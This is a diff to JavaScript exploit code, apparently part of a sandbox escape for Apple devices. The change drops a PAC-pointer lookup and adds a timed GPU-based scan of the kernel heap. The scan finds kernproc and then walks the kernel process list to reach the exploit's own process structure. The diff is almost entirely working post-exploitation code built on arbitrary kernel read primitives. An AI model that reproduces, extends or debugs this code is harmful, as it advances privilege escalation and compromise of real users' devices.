@@ -6367,7 +6367,7 @@
     LOG("[SBX] verification failed, fd=" + test_fd);
     return false;
   }
-  // Find our proc by dereferencing data_page PAC pointers (kernel global variable addresses)
+  // Find our proc by scanning kernel memory for allproc → kernproc → walk to our proc
   function find_our_proc() {
     let our_pid = gpu_fcall(func_resolve("getpid"));
     LOG(`[SBX] our pid = ${our_pid}`);
@@ -6378,139 +6378,93 @@
       return 0n;
     }
 
-    // Re-derive data_page from proc_name symbol (same as M5 phase)
-    let pn = gpuDlsym(0xFFFFFFFFFFFFFFFEn, "proc_name");
-    if (pn == 0n) { LOG(`[SBX] gpuDlsym("proc_name") returned 0`); return 0n; }
-    let pn_addr = pn.noPAC();
-    let dp = (pn_addr + 0x40n + 0x19cefn * 4096n) & ~0xFFFn;
-    LOG(`[SBX] data_page = ${dp.hex()}, kernel_base = ${kernel_base.hex()}`);
-    LOG(`[SBX] pn_addr = ${pn_addr.hex()}, pn_raw = ${pn.hex()}`);
-    LOG(`[SBX] === find_our_proc v3 ===`);
+    LOG(`[SBX] === find_our_proc v4 (kernel scan) ===`);
+    LOG(`[SBX] kernel_base = ${kernel_base.hex()}`);
 
-    // Scan data_page for PAC kernel pointers (userspace read, safe)
-    // These are kernel __DATA_CONST global variable addresses (kernproc, allproc, etc.)
-    // Dereference each one with GPU kernel read and check if it points to a valid proc
-    let kernproc_addr = 0n;
-    let proc0 = 0n;
-    let pac_count = 0;
-    let text_deref_ok = 0;
-    let text_deref_fail = 0;
-    let kc_skipped = 0;
-    let pac_diag = [];   // collect per-pointer diagnostics, log after loop
-    for (let off = 0n; off < 0x1000n; off += 8n) {
-      let raw;
-      try { raw = uread64(dp + off); } catch(e) { continue; }
-      if (raw == 0n || raw == 0xffffffffffffffffn) continue;
-      if ((raw >> 60n) < 0x8n) continue;
-      let kern_va = xpac_full(raw);
-      pac_count++;
-
-      let offset_from_kb = kern_va - kernel_base;
-      // Sanity: kernel VA must be within 16MB of kernel_base
-      if (kern_va < kernel_base || offset_from_kb > 0x1000000n) {
-        pac_diag.push(`+0x${off.toString(16)}: raw=${raw.hex()} KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} SKIP(out_of_range)`);
-        kc_skipped++;
-        continue;
-      }
-      if (kern_va & 0x7n) {
-        pac_diag.push(`+0x${off.toString(16)}: raw=${raw.hex()} KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} SKIP(misaligned)`);
-        continue;
-      }
-
-      // All kernel VA candidates: try dereferencing via GPU (GPU can read kernel data)
-      // This includes __TEXT-range pointers — they might be kernel global variable addresses
-      // that happen to be at offsets within __TEXT (e.g. __DATA_CONST at small offsets)
-      // The original code skipped __TEXT range entirely; now we try dereferencing.
-      let val;
+    // Helper: verify a candidate kernel address looks like kernproc (PID=0, comm="kernel")
+    function verify_kernproc(addr) {
       try {
-        val = uread64(kern_va);
-        text_deref_ok++;
-        pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} derefOK val=0x${val.toString(16)}`);
-      } catch(e) {
-        text_deref_fail++;
-        pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} derefFAIL`);
-        continue;
-      }
-
-      if ((val >> 60n) < 0x8n) continue;
-      let maybe_proc = xpac_full(val);
-      if (!is_kernel_addr(maybe_proc)) continue;
-      if (maybe_proc & 0x7n) continue;
-
-      pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} -> proc?=${maybe_proc.hex()}`);
-
-      let pid;
-      try { pid = uread32(maybe_proc + 0x60n); } catch(e) { continue; }
-
-      if (pid == 0n) {
+        let pid = uread32(addr + 0x60n);
+        if (pid != 0n) return false;
         let comm = "";
-        try {
-          for (let ci = 0n; ci < 7n; ci++) {
-            let c = uread8(maybe_proc + 0x268n + ci);
-            if (!c) break;
-            comm += String.fromCharCode(c);
-          }
-        } catch(e) {}
-        if (comm == "kernel") {
-          kernproc_addr = kern_va;
-          proc0 = maybe_proc;
-          pac_diag.push(`>>> FOUND kernproc at ${kern_va.hex()}, proc0=${proc0.hex()}`);
+        for (let ci = 0n; ci < 8n; ci++) {
+          let c = uread8(addr + 0x268n + ci);
+          if (!c) break;
+          comm += String.fromCharCode(c);
+        }
+        return comm === "kernel";
+      } catch(e) { return false; }
+    }
+
+    let kernproc_addr = 0n;
+    let scan_start = Date.now();
+
+    // Enable GPU read timeout for safe kernel scanning (100ms per spin-wait)
+    // If a page is unmapped in GPU IOMMU, the GPU hangs. Timeout lets us skip it.
+    gpu_read_timeout_ms = 100;
+    gpu_read_timed_out = false;
+
+    // Scan kernel heap for kernproc directly
+    // kernproc: PID=0 at offset 0x60, comm="kernel" at offset 0x268
+    let heap_start = 0xFFFFFFF080000000n;
+    let heap_end = kernel_base;
+    let pages_scanned = 0;
+    let candidates = 0;
+    let timeouts = 0;
+
+    LOG(`[SBX] Scanning kernel heap ${heap_start.hex()}..${heap_end.hex()} for kernproc (timeout=100ms)...`);
+    for (let page = heap_start; page < heap_end; page += 0x1000n) {
+      pages_scanned++;
+      if ((pages_scanned & 0xFFF) === 0) {
+        let mb = ((page - heap_start) >> 20n);
+        LOG(`[SBX]   heap scan: ${mb}MB / ~${((heap_end - heap_start) >> 20n)}MB, ${candidates} cands, ${timeouts} timeouts`);
+      }
+      // Quick readability test with timeout — skip unmapped pages
+      gpu_read_timed_out = false;
+      uread64(page);
+      if (gpu_read_timed_out) { timeouts++; continue; }
+      // Check PID at 0x100-byte intervals (covers all 16-byte-aligned struct starts)
+      for (let off = 0x60n; off < 0x1000n; off += 0x100n) {
+        let pid_addr = page + off;
+        gpu_read_timed_out = false;
+        let pid = uread32(pid_addr);
+        if (gpu_read_timed_out) break; // page partially unmapped, skip rest
+        if (pid != 0n) continue;
+        candidates++;
+        let base = pid_addr - 0x60n;
+        gpu_read_timed_out = false;
+        if (verify_kernproc(base)) {
+          kernproc_addr = base;
+          LOG(`[SBX] >>> FOUND kernproc at ${base.hex()} (${pages_scanned} pages, ${candidates} candidates)`);
           break;
         }
       }
+      if (kernproc_addr != 0n) break;
     }
-    // Flush all diagnostics in a single LOG call
-    LOG(`[SBX] data_page scan: ${pac_count} PAC ptrs, ${text_deref_ok} derefOK, ${text_deref_fail} derefFAIL, ${kc_skipped} out_of_range`);
-    for (let d of pac_diag) LOG(`[SBX]   ${d}`);
+    // Disable timeout, restore normal GPU operation
+    gpu_read_timeout_ms = 0;
+    let scan_ms = Date.now() - scan_start;
+    LOG(`[SBX] Heap scan done: ${pages_scanned} pages, ${candidates} cands, ${timeouts} timeouts, kernproc=${kernproc_addr.hex()}, ${scan_ms}ms`);
 
-    if (proc0 == 0n) {
-      LOG(`[SBX] kernproc not found via data_page PAC pointers`);
-      // Fallback: try scanning a wider range — multiple data pages around proc_name
-      LOG(`[SBX] trying fallback: scan 4 data pages around proc_name...`);
-      for (let page_off = -4096n; page_off <= 4096n; page_off += 4096n) {
-        let dp2 = (dp + page_off) & ~0xFFFn;
-        if (dp2 == dp) continue;
-        for (let off = 0n; off < 0x1000n; off += 8n) {
-          let raw;
-          try { raw = uread64(dp2 + off); } catch(e) { continue; }
-          if (raw == 0n || raw == 0xffffffffffffffffn) continue;
-          if ((raw >> 60n) < 0x8n) continue;
-          let kv = xpac_full(raw);
-          if (kv < kernel_base || kv - kernel_base > 0x1000000n) continue;
-          if (kv & 0x7n) continue;
-          let v;
-          try { v = uread64(kv); } catch(e) { continue; }
-          if ((v >> 60n) < 0x8n) continue;
-          let mp = xpac_full(v);
-          if (!is_kernel_addr(mp)) continue;
-          let pid;
-          try { pid = uread32(mp + 0x60n); } catch(e) { continue; }
-          if (pid == 0n) {
-            let comm = "";
-            try { for (let ci = 0n; ci < 7n; ci++) { let c = uread8(mp + 0x268n + ci); if (!c) break; comm += String.fromCharCode(c); } } catch(e) {}
-            if (comm == "kernel") { proc0 = mp; kernproc_addr = kv; LOG(`[SBX] kernproc found in fallback page ${dp2.hex()}`); break; }
-          }
-        }
-        if (proc0 != 0n) break;
-      }
-    }
-
-    if (proc0 == 0n) {
-      LOG(`[SBX] kernproc not found in any page, returning 0`);
+    if (kernproc_addr == 0n) {
+      LOG(`[SBX] kernproc not found in any scan, returning 0`);
       return 0n;
     }
 
-    // Walk proc list from proc0 (PID=0) to find our proc
-    let proc = proc0;
+    // Walk proc list from kernproc to find our proc
+    LOG(`[SBX] Walking proc list from kernproc ${kernproc_addr.hex()}...`);
+    let proc = kernproc_addr;
     for (let i = 0; i < 4096 && is_kernel_addr(proc); i++) {
-      let pid = uread32(proc + 0x60n);
+      let pid;
+      try { pid = uread32(proc + 0x60n); } catch(e) { break; }
       if (pid == our_pid) {
         LOG(`[SBX] found our proc at ${proc.hex()} (pid=${pid})`);
         return proc;
       }
-      let next = uread64(proc);
-      if (!next || !is_kernel_addr(xpac_full(next))) break;
-      proc = xpac_full(next);
+      let next;
+      try { next = xpac(uread64(proc)); } catch(e) { break; }
+      if (!next || !is_kernel_addr(next)) break;
+      proc = next;
     }
 
     LOG(`[SBX] our proc (pid=${our_pid}) not found in proc list`);
